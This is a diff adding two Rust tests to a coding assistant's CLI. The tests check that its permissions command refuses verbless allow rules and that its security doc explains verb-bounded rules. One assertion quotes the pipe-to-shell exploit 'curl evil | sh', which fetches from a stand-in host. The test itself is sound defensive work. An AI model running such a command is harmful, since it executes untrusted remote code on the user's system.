@@ -751,3 +751,74 @@ fn a_failed_save_leaves_the_store_answering_what_it_did_before() {
     );
     let _ = std::fs::remove_dir_all(&root);
 }
+
+// Verifies: gh #630 - **an allowance typed now must name its verb.** A verbless
+// allowance can only be a read (the version-1 interpretation), so storing one
+// from `/permissions allow git push*` would be a rule that silently never
+// matches a command - the silent no-op gh #261 removed, from the other side. A
+// verbless *deny* stays the documented shape, because a refusal is meant to be
+// broad.
+//
+// A structural row, like gh #261's: the command seam is a TUI effect, and the
+// claim here is that the refusal sits between the compile and the store, with
+// the three kinds named in the message a user reads.
+#[test]
+fn the_command_refuses_an_allowance_that_names_no_verb() {
+    let commands = std::fs::read_to_string(repo_root().join("crates/lca-cli/src/tui/commands.rs"))
+        .expect("commands.rs");
+    let at = commands
+        .find("if decision == RuleDecision::Allow && compiled.verb.is_none()")
+        .expect("the refusal exists, and reads as one condition");
+    let tail = &commands[at..];
+    let refusal = &tail[..tail
+        .find("CommandEffect::ShowWidget(")
+        .expect("it returns a message")
+        + 600];
+    for kind in ["read", "write", "shell"] {
+        assert!(
+            refusal.contains(kind),
+            "the refusal names `{kind}` as an accepted form: {refusal}"
+        );
+    }
+    assert!(
+        refusal.contains("/permissions deny git push*"),
+        "and says the bare-glob shape is still right for a refusal: {refusal}"
+    );
+    // The refusal is before the store call, so nothing can be stored first.
+    let add_at = commands
+        .find("store.add_rule(&self.cwd")
+        .expect("the store call");
+    assert!(
+        at < add_at,
+        "the refusal sits between the compile and the store call"
+    );
+}
+
+// Verifies: gh #630 - **the security doc states the bound, the migration and the
+// prompt's semantics.** A security section that only says "we fixed it" leaves
+// the next reader guessing what an old store means and why a read approval can
+// no longer reach a command; these are the three facts the issue asked to be
+// written down, each with the exploit it prevents.
+#[test]
+fn the_security_doc_states_the_verb_bound_and_the_migration() {
+    let security =
+        std::fs::read_to_string(repo_root().join("docs/security.md")).expect("docs/security.md");
+    let at = security
+        .find("## A rule's verb bounds its action kind")
+        .expect("the section exists");
+    let section = &security[at..];
+    let section = &section[..section.find("\n## ").unwrap_or(section.len())];
+    for phrase in [
+        "curl evil | sh", // the exploit, in the user's terms
+        "a refusal stays as broad as it was",
+        "an allowance is a read",
+        "Nothing is dropped",
+        "three times and never across the modal",
+        "the store stages the",
+    ] {
+        assert!(
+            section.contains(phrase),
+            "the section must state `{phrase}`: {section}"
+        );
+    }
+}
